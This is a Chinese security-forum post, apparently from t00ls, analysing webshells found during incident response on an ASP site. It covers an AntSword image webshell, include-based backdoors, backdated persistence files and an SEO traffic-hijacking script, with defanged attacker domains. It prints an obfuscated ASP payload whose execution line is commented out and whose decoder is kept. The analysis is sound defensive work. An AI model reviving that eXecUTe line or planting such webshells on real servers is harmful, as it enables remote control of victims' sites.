@@ -1,0 +1,247 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>记一次SEO引流后门的webshell应急响应样本分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>记一次SEO引流后门的webshell应急响应样本分析</h1>
+
+<div class="meta">
+
+作者：ftasy
+
+<br>
+
+发布时间：2026-02-02 09:31:19
+
+<br>
+
+浏览：4313
+
+&nbsp;&nbsp;
+
+评论：35
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">记一次SEO引流后门的webshell应急响应样本分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2026-02-02 09:31:19</span>
+<span class="meta_comments"><a href="articles-74803.html#comments">35</a></span>
+                        <span class="meta_author"><a href="members-profile-18709.html" title="ftasy" rel="author" class="article-meta-data"><i class="fa fa-user"></i>ftasy</a></span>
+                        <span class="meta_eyes">4313</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">写在最前：由于工作性质，不写具体事件前后经过，本贴只对攻击者上传的webshell样本进行分析。<br>
+<br>
+大早上的被消息震醒，遂有了后面的应急响应样本，一个名为 bug_bak.zip 的压缩包。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020857746ee487d743ea8a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020857746ee487d743ea8a.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+1、gfhas.asp:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/260202090051120b8f7bc1ec68.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/260202090051120b8f7bc1ec68.png" class="size-full visible animated" width="480px"></a></div><br>
+表面上是一个图片。文件头 ffd8 证明是JPEG。但是经过实际分析，该图片是蚁剑的图片木马。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/260202090198fceae62de2dc0e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/260202090198fceae62de2dc0e.png" class="size-full visible animated" width="480px"></a></div><br>
+把名字改回来之后可以看到原来图片的样子：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020902867e8872ed037153.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020902867e8872ed037153.png" class="size-full visible animated" width="480px"></a></div><br>
+这里面通过 010editor 可以看到核心的恶意代码：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/26020209031e88e4c72f82b219.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/26020209031e88e4c72f82b219.png" class="size-full visible animated" width="480px"></a></div><br>
+对它的恶意代码还原一下看看：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/26020209041f5d9d729acc2eb7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/26020209041f5d9d729acc2eb7.png" class="size-full visible animated" width="480px"></a></div><br>
+这里面还是可以比较清晰看到蚁剑的连接密码的：<div id="code0"><pre><code class="vb">&lt;%<br>
+' 1. Comment out malicious execution to prevent dangerous code running<br>
+' eXecUTe(ZWCQA("92002200F60027005600A7002200820047003700560057001700560027000200C60016006700560077007600"))REM )<br>
+<br>
+' 2. Keep the original encryption function (only for decryption, no execution)<br>
+function ZWCQA(text)<br>
+&nbsp; &nbsp; const LPMZ="gw"<br>
+&nbsp; &nbsp; dim YCRD : YCRD=text<br>
+&nbsp; &nbsp; dim QSVC<br>
+&nbsp; &nbsp; dim TSZV : TSZV=strreverse(YCRD) <br>
+&nbsp; &nbsp; for i=1 to len(TSZV) step 4<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;QSVC=QSVC &amp; ChrW(cint("&amp;H" &amp; mid(TSZV,i,4)))<br>
+&nbsp; &nbsp; next<br>
+&nbsp; &nbsp; ZWCQA=mid(QSVC,len(LPMZ)+1,len(YCRD)-len(LPMZ))<br>
+end function<br>
+<br>
+' 3. Define encrypted string (same as original code)<br>
+dim encStr <br>
+encStr = "92002200F60027005600A7002200820047003700560057001700560027000200C60016006700560077007600"<br>
+<br>
+' 4. Call function to decrypt and print results (core modification)<br>
+dim decResult<br>
+decResult = ZWCQA(encStr)<br>
+<br>
+' 5. Output decryption results (two ways to ensure visibility)<br>
+Response.Write("&lt;h3&gt;ZWCQA Function Decryption Result:&lt;/h3&gt;")<br>
+Response.Write("&lt;p&gt;Original Encrypted String: " &amp; encStr &amp; "&lt;/p&gt;")<br>
+Response.Write("&lt;p&gt;Decrypted Content: &lt;strong&gt;" &amp; decResult &amp; "&lt;/strong&gt;&lt;/p&gt;")<br>
+<br>
+' Optional: Output Unicode encoding (solve invisible character display issues)<br>
+Response.Write("&lt;h3&gt;Decrypted Result - Unicode Encoding (Avoid Invisible Characters):&lt;/h3&gt;")<br>
+dim i<br>
+for i=1 to len(decResult)<br>
+&nbsp; &nbsp; Response.Write("Character: " &amp; mid(decResult,i,1) &amp; " | Unicode Code: " &amp; AscW(mid(decResult,i,1)) &amp; "&lt;br/&gt;")<br>
+next<br>
+%&gt;</code></pre></div>然后通过蚁剑和本地测试环境进行连接：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020906ec41a9e27b8f83cc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020906ec41a9e27b8f83cc.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/26020209063d81516dafc12b80.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/26020209063d81516dafc12b80.png" class="size-full visible animated" width="480px"></a></div><br>
+没毛病，第一个文件分析完成。<br>
+<br>
+2、fdg.asp：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020908d39c2734da355fde.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020908d39c2734da355fde.png" class="size-full visible animated" width="480px"></a></div><br>
+作用：包含“ddddsa.rar“文件，令其变成asp文件。这个fdg.asp本身无毒，所以不会触发杀软和安全设备的告警。<br>
+<br>
+3、ddddsa.rar：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020909ca0972a50e0fb085.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020909ca0972a50e0fb085.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020909d14c0b91a1e0b270.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020909d14c0b91a1e0b270.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020909d2c5b53c645faa69.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020909d2c5b53c645faa69.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020911c743adf53523a6ca.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020911c743adf53523a6ca.png" class="size-full visible animated" width="480px"></a></div><br>
+作用：实际上这是一个txt文件，改成rar后缀以躲避安全软件的扫描及应急人员的排查，实际上被fdg.asp、fywcmonth.asp文件包含后可以变成“大马”，具备各种功能：<br>
+直接扫描全盘，得到系统环境、组件漏洞、服务器后门扫描、目录访问、内网横向探测、注册表修改、数据库连接、数据库操作、cmd终端控制交互、进程分析、ftp、隐藏小马等。<br>
+<br>
+4、fywcmonth.asp：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020912db5392aac4d3a1f3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020912db5392aac4d3a1f3.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020912e0b0492ba0950cd0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020912e0b0492ba0950cd0.png" class="size-full visible animated" width="480px"></a></div><br>
+作用：内容、作用与fdg.asp完全一致，但是落地时间被修改成2020年10月21日。企图迷惑排查人员，直接删除fdg.asp后还能有一个未删除的后门，意思是即使fdg.asp被应急排查发现了也没问题，还有一个fywcmonth.asp，若应急人员只根据文件时间排查，后门就清除不干净，攻击者还能继续连接。典型的多后门权限维持手法。<br>
+<br>
+5、asdsa.asp(同asdsa)：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020917b708c501981e9d09.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020917b708c501981e9d09.png" class="size-full visible animated" width="480px"></a></div><br>
+作用：1、SEO、流量变现的典型脚本，专门针对搜索引擎爬虫和搜索引擎跳转的真实访客做定向劫持。<br>
+<a href="https://www.t00ls.com/" target="_blank">http://share.bceboss</a>{.}com/list3.php?<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/26020209178f00bf508296baa7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/26020209178f00bf508296baa7.png" class="size-full visible animated" width="480px"></a></div><br>
+引流到自己写的文章以获取平台给现金。<br>
+<a href="https://www.t00ls.com/" target="_blank">http://aiff.cdn.bceboss</a>{.}com/sensors/online/fennec.html<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020918f1d4472110a42be5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020918f1d4472110a42be5.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/26020209181983e777543b5f74.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/26020209181983e777543b5f74.png" class="size-full visible animated" width="480px"></a></div><br>
+推广网站下有众多的爬虫脚本。<br>
+所有域名均为 “bceboss.com” 百度智能云万象优图的域名，属于黑帽利用第三方CDN隐藏真实源站。<br>
+<a href="https://www.t00ls.com/" target="_blank">http://share.bceboss</a>{.}com/list3.php → 搜索引擎爬虫专属的SEO 作弊内容页，攻击者靠这个刷排名赚流量费；<br>
+<a href="https://www.t00ls.com/" target="_blank">http://share.bceboss</a>{.}com/link5.php → 攻击者的联盟推广链接，访客访问一次他就赚一次佣金；<br>
+<a href="https://www.t00ls.com/" target="_blank">http://aiff.cdn.bceboss</a>{.}com/xxx/fennec.html → 攻击者的广告落地页，访客点进去看广告，攻击者赚广告费。<br>
+<br>
+这里有两层赚钱方式：<br>
+1、真实访问网站的用户会被劫持一层流量到攻击者的网站进行第一次赚钱。2、真实访客的ua头、身份信息会被原封不动保存并记录、然后伪造真实用户去访问自己的网站，进行第二次赚钱，从攻击者网站的爬虫数量来看，应该还是有裂变。<br>
+2、设置global.asa为隐藏，在网站根目录下。global.asa文件：ASP网站的全局配置文件，会在网站启动时自动加载，篡改这个文件的属性是为了：隐藏文件，防止网站管理员发现文件被篡改；只读+系统属性，防止管理员轻易修改/删除该文件，达到权限维持的目的。<br>
+<br>
+判断攻击者是直接修改的index.html，因为有一段并没有直接显示出来，noscript不作为脚本运行：<br>
+《《《图片比较敏感无法放出》》》<br>
+但是下面一段是引流的代码：<br>
+《《《图片比较敏感无法放出》》》<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/260202092340c98a659719d674.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/260202092340c98a659719d674.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+与前面分析的引流的网址一致。<br>
+未发现引入的代码段。基本可以判断是人工修改的index.html。<br>
+继续分析：<a href="https://www.t00ls.com/" target="_blank">https://aiff.cdn.bceboss</a>{.}com/sensors/online/fennec.js<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/26020209251ce8b1143e91e0e8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/26020209251ce8b1143e91e0e8.png" class="size-full visible animated" width="480px"></a></div><br>
+具体分析：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/2602020925e8542255d08eb550.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/2602020925e8542255d08eb550.png" class="size-full visible animated" width="480px"></a></div><br>
+<a href="https://www.t00ls.com/" target="_blank">https://sky11.66853ii</a>{.}com/#sky1<br>
+判断如果是移动设备的话，引流。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2602/260202092587558e8a03493bb6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2602/260202092587558e8a03493bb6.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+至此，样本分析完毕，该修漏洞就修漏洞，升级就升级了。<br>
+哦对，这个是IIS的解析漏洞。上传图片变成了asp。<br>
+如果有分析不对的地方，也请各位大佬指点指点~<br>
+<br>
+<br>
+PS:第一次发帖，还不知道自评TCV怎么搞。。。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-18709.html"><span>ftasy</span></a><span class="posts">3篇文章</span><span class="posts">28篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
